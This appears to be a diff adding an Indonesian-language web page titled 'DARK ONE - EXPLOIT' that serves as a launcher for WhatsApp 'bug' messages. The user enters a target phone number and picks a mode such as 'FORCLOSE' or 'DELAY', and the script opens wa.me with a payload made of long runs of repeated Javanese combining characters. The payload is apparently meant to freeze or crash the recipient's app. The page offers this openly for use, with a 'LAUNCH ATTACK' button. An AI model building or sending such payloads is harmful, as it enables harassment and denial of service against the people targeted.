@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DARK ONE - EXPLOIT</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Permanent+Marker&family=Poppins:wght@400;700&display=swap');
+
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #000;
+            color: white;
+            font-family: 'Poppins', sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            overflow: hidden;
+        }
+
+        /* Logo Dark One Style */
+        .logo {
+            font-family: 'Permanent Marker', cursive;
+            font-size: 80px;
+            margin-bottom: 40px;
+            letter-spacing: -2px;
+            text-shadow: 4px 4px 0px rgba(128, 0, 128, 0.8);
+            user-select: none;
+        }
+
+        .logo span {
+            color: #7b00ff;
+        }
+
+        /* Container Box */
+        .container {
+            width: 85%;
+            max-width: 400px;
+            padding: 40px 20px;
+            border: 2px solid #7b00ff;
+            border-radius: 30px;
+            background: rgba(15, 0, 30, 0.6);
+            box-shadow: 0 0 25px rgba(123, 0, 255, 0.3);
+            backdrop-filter: blur(5px);
+        }
+
+        .input-group {
+            margin-bottom: 25px;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            margin-left: 10px;
+            color: #d400ff;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 15px 20px;
+            background: rgba(0, 0, 0, 0.5);
+            border: 2px solid #7b00ff;
+            border-radius: 20px;
+            color: white;
+            font-size: 14px;
+            box-sizing: border-box;
+            outline: none;
+            text-transform: uppercase;
+            transition: 0.3s;
+        }
+
+        input:focus, select:focus {
+            box-shadow: 0 0 10px #7b00ff;
+        }
+
+        input::placeholder {
+            color: rgba(255, 255, 255, 0.3);
+        }
+
+        /* Button Gradient Style */
+        .btn-launch {
+            width: 100%;
+            padding: 15px;
+            border: none;
+            border-radius: 20px;
+            background: linear-gradient(90deg, #7b00ff, #d400ff);
+            color: white;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: 0.3s;
+            text-transform: uppercase;
+            box-shadow: 0 4px 15px rgba(123, 0, 255, 0.4);
+        }
+
+        .btn-launch:hover {
+            opacity: 0.9;
+            transform: translateY(-2px);
+        }
+
+        .btn-launch:active {
+            transform: scale(0.95);
+        }
+
+        /* Credit line */
+        .footer-text {
+            position: absolute;
+            bottom: 20px;
+            font-size: 10px;
+            color: #7b00ff;
+            letter-spacing: 2px;
+            opacity: 0.6;
+        }
+
+    </style>
+</head>
+<body>
+
+    <div class="logo">DARK<span>ONE</span></div>
+
+    <div class="container">
+        <div class="input-group">
+            <label>Target Number</label>
+            <input type="text" id="target" placeholder="MASUKAN NO TARGET">
+        </div>
+
+        <div class="input-group">
+            <label>Select Bug Exploit Type</label>
+            <select id="method">
+                <option value="blank">SELECT EXPLOIT DARK ONE</option>
+                <option value="blank">DARK ONE BLANK RENDER</option>
+                <option value="forclose">DARK ONE FORCLOSE 24J</option>
+                <option value="delay">DARK ONE ULTIMATE DELAY</option>
+            </select>
+        </div>
+
+        <button class="btn-launch" id="sendBtn">LAUNCH ATTACK</button>
+    </div>
+
+    <div class="footer-text">AUTHORIZED ACCESS ONLY - COMMANDER AGUS</div>
+
+    <script>
+        // Payload karakter unik "Yatim" yang lu kirim tadi, Gus.
+        const templates = {
+            blank: `𝐯𝐢𝐱𝐳𝐳 𝐛𝐥𝐚𝐧𝐤 ꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾ`,
+            forclose: `𝐯𝐢𝐱𝐳𝐳 𝐟𝐨𝐫𝐜𝐥𝐨𝐬𝐞 𝟐𝟒𝐣 ⚡︎ ꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾ`,
+            delay: `𝐀𝐦𝐚𝐧 𝐛𝐚𝐧𝐠? ꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦽꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾ`
+        };
+
+        document.getElementById('sendBtn').addEventListener('click', function() {
+            const num = document.getElementById('target').value.replace(/[^0-9]/g,'');
+            const method = document.getElementById('method').value;
+
+            if(!num) {
+                alert("Woi Gus, isi nomor targetnya dulu!");
+                return;
+            }
+
+            // Membuka WhatsApp dengan pesan bug
+            const msg = encodeURIComponent(templates[method] || templates.blank);
+            window.open(`https://wa.me/${num}?text=${msg}`, '_blank');
+        });
+    </script>
+</body>
+</html>
